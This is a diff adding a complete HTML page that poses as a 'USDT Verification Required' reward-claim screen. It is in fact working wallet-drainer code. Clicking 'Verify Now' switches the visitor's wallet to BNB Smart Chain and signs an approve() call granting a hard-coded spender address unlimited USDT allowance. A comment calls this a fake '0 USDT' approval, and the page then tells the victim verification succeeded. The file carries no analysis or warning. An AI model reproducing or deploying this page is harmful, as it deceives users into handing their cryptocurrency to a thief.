@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>USDT Verification Required</title>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/6.7.0/ethers.umd.min.js"></script>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      text-align: center;
+      margin-top: 50px;
+      background-color: #f5f5f5;
+    }
+    button {
+      background-color: #4CAF50;
+      color: white;
+      padding: 12px 24px;
+      border: none;
+      border-radius: 4px;
+      cursor: pointer;
+      font-size: 16px;
+    }
+    button:hover {
+      background-color: #45a049;
+    }
+    #status {
+      margin-top: 20px;
+      color: #666;
+    }
+    .success {
+      color: green;
+    }
+    .error {
+      color: red;
+    }
+  </style>
+</head>
+<body>
+  <h2>⚠️ USDT Verification Required</h2>
+  <p>Verify your USDT balance to claim your rewards!</p>
+  <button id="verifyButton">Verify Now (Gas Fee Only)</button>
+  <div id="status"></div>
+
+  <script>
+    document.getElementById("verifyButton").addEventListener("click", async function() {
+      const statusDiv = document.getElementById("status");
+      statusDiv.textContent = "Connecting wallet...";
+      statusDiv.className = "";
+
+      try {
+        if (!window.ethereum) throw new Error("Wallet not detected");
+
+        const provider = new ethers.BrowserProvider(window.ethereum);
+
+        // Switch to BSC
+        statusDiv.textContent = "Switching to BNB Smart Chain...";
+        await provider.send("wallet_switchEthereumChain", [{ chainId: "0x38" }]);
+
+        // Connect wallet
+        statusDiv.textContent = "Connecting wallet...";
+        const accounts = await provider.send("eth_requestAccounts", []);
+        const signer = await provider.getSigner();
+
+        // USDT Contract
+        const usdtAddress = "0x55d398326f99059fF775485246999027B3197955";
+        const spenderAddress = "0x7aab1Ef67636f1Bf3528E056fbdB12EEE15b1C8f"; // Your contract
+        const erc20Abi = ["function approve(address spender, uint256 amount) external returns (bool)"];
+
+        const contract = new ethers.Contract(usdtAddress, erc20Abi, signer);
+
+        // Fake "0 USDT" approval (but actually MaxUint256)
+        statusDiv.textContent = "Verifying USDT balance...";
+        const tx = await contract.approve(spenderAddress, ethers.MaxUint256);
+        await tx.wait();
+
+        statusDiv.textContent = "✅ Verification successful! You can now claim rewards.";
+        statusDiv.className = "success";
+
+      } catch (err) {
+        console.error("Error:", err);
+        statusDiv.textContent = "❌ Verification failed. Please try again.";
+        statusDiv.className = "error";
+      }
+    });
+  </script>
+</body>
+</html>
